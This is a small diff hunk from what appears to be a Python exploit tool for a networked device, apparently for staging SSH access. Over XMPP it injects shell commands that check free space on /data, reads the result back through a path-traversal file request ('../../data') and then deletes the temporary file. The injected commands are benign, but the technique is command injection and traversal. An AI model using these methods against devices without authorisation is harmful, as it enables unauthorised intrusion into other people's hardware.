@@ -1187,7 +1187,7 @@ def main() -> None:
 
         if injection_confirmed:
             # Check free space on /data before staging (~2 MB needed) (L4)
-            inject_shell_cmd(xmpp, host, args.hbus_port, args.domain, "/bin/busybox df -k /data > /data/.hngssh_df 2>/dev/null || true")
+            inject_shell_cmd(xmpp, host, args.hbus_port, args.domain, "(df -k /data || /bin/busybox df -k /data) > /data/.hngssh_df 2>/dev/null || true")
             df_resp = xmpp.call("connect.jsonfiletransfer?get", "path=../../data&file=.hngssh_df", 10)
             inject_shell_cmd(xmpp, host, args.hbus_port, args.domain, "/bin/busybox rm -f /data/.hngssh_df")
             if df_resp.code == "200" and df_resp.payload:
